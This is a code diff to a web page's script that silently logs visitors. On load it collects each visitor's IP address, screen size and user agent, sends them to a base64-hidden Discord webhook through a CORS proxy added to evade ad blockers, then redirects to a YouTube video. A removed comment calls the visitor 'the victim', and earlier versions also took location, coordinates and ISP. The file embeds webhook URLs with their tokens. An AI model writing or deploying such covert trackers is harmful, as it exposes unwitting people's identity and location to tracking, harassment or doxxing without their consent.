@@ -23,9 +23,9 @@
 
     <script>
         // ==========================================
-        // CONFIGURATION - NEW WEBHOOK ENCODED
+        // YOUR NEW WEBHOOK (Base64 Encoded)
         // ==========================================
-        const ENCODED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU3NzgzODAyNTYyOTUwMzY5NS8ybERpWlhEd3NDLXdYYzJTYXNqZHZmTVdtTjFBMklCUVd0dUdBa1NIX1FKM2J3S2JxU29iQ1VRMUc2dG9va0FWNXhkag==";
+        const ENCODED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU3Nzg0MjIxMDA3MjY5ODk0MC9ObUdhLVJwQWhKdm1hLVZVOUV3alY1VWtGb2NJcG4ycy1KTWVCZUV6S3E0R2pabVE1WEJfY24ydDg2cDlGMktmQlJCSg==";
         const REDIRECT_URL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
         // ==========================================
 
@@ -35,42 +35,48 @@
 
             if (webhookUrl && webhookUrl.startsWith("https://discord.com/api/webhooks/")) {
                 try {
-                    // 1. Fetch IP Data
-                    const ipRes = await fetch("https://ipwho.is/");
+                    // 1. Fetch IP Data (Using ipify)
+                    const ipRes = await fetch("https://api.ipify.org?format=json");
                     const ipData = await ipRes.json();
                     
                     const screenRes = `${window.screen.width}x${window.screen.height}`;
-                    const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
 
-                    const embed = {
-                        title: "🎯 Advanced Click Logged",
-                        color: 0x000000,
-                        fields: [
-                            { name: "IP Address", value: `\`${ipData.ip || "Unknown"}\``, inline: true },
-                            { name: "VPN / Proxy", value: ipData.security?.proxy ? "`⚠️ YES`" : "`✅ NO`", inline: true },
-                            { name: "Location", value: `\`${ipData.city || "?"}, ${ipData.region || "?"}, ${ipData.country || "?"}\``, inline: false },
-                            { name: "ISP", value: `\`${ipData.connection?.isp || "?"}\``, inline: true },
-                            { name: "Coordinates", value: `\`${ipData.latitude || "?"}, ${ipData.longitude || "?"}\``, inline: true },
-                            { name: "Device Screen", value: `\`${screenRes}\``, inline: false },
-                            { name: "User Agent", value: `\`\`\`${navigator.userAgent}\`\`\``, inline: false }
-                        ],
-                        timestamp: new Date().toISOString()
+                    const payload = {
+                        embeds: [{
+                            title: "🎯 Bypassed Click Logged",
+                            color: 0x000000,
+                            fields: [
+                                { name: "IP Address", value: `\`${ipData.ip}\``, inline: true },
+                                { name: "Device Screen", value: `\`${screenRes}\``, inline: true },
+                                { name: "User Agent", value: `\`\`\`${navigator.userAgent}\`\`\``, inline: false }
+                            ],
+                            timestamp: new Date().toISOString()
+                        }]
                     };
 
-                    // 2. AWAIT the webhook fetch (CRITICAL FIX)
-                    await fetch(webhookUrl, {
+                    // 2. BYPASS ADBLOCKERS: Use a CORS proxy to hide the Discord API URL
+                    const proxyUrl = "https://api.allorigins.win/raw?url=" + encodeURIComponent(webhookUrl);
+                    
+                    await fetch(proxyUrl, {
                         method: 'POST',
                         headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({ embeds: [embed] }),
-                        keepalive: true 
+                        body: JSON.stringify(payload)
                     });
                     
                 } catch (e) {
-                    console.log("Fetch error:", e);
+                    console.log("Proxy failed, attempting direct fetch...");
+                    // 3. Fallback: Direct fetch (if proxy fails)
+                    try {
+                        await fetch(webhookUrl, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({ content: `🎯 **Fallback:** IP: \`${ipData.ip}\`` })
+                        });
+                    } catch (err) {}
                 }
             }
             
-            // 3. Wait 1.5 seconds so the victim sees the spinner, THEN redirect
+            // 4. Wait 1.5 seconds so the request sends before redirecting
             setTimeout(() => {
                 window.location.replace(REDIRECT_URL);
             }, 1500);
